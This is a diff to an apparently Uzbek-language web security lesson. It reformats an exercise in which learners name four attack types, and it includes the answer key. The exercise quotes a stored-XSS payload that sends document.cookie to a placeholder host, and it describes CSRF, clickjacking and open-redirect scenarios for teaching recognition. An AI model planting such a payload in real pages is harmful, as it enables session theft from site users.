@@ -444,7 +444,12 @@ Saytni chiqarishdan oldin har qatorni belgilab chiqing:
 ## Mashqlar
 
 :::: ex oson | Hujum turini aniqlang
-Qaysi hujum turi: 1) izohda `<img src=x onerror=fetch('//e.com?c='+document.cookie)>`; 2) `evil.com` dagi yashirin forma `app.uz/api/tasks/1` ga DELETE yuboradi; 3) saytingiz shaffof iframe ichida ochilib, “O‘chirish” tugmasi ustiga “Sovg‘a olish” yozuvi qo‘yilgan; 4) `/login?next=https://app-uz.com`.
+Qaysi hujum turi:
+
+1. izohda `<img src=x onerror=fetch('//e.com?c='+document.cookie)>`
+2. `evil.com` dagi yashirin forma `app.uz/api/tasks/1` ga DELETE yuboradi
+3. saytingiz shaffof iframe ichida ochilib, “O‘chirish” tugmasi ustiga “Sovg‘a olish” yozuvi qo‘yilgan
+4. `/login?next=https://app-uz.com`
 ::: ans
 1) Stored XSS. 2) CSRF. 3) Clickjacking. 4) Open redirect (fishing uchun).
 :::
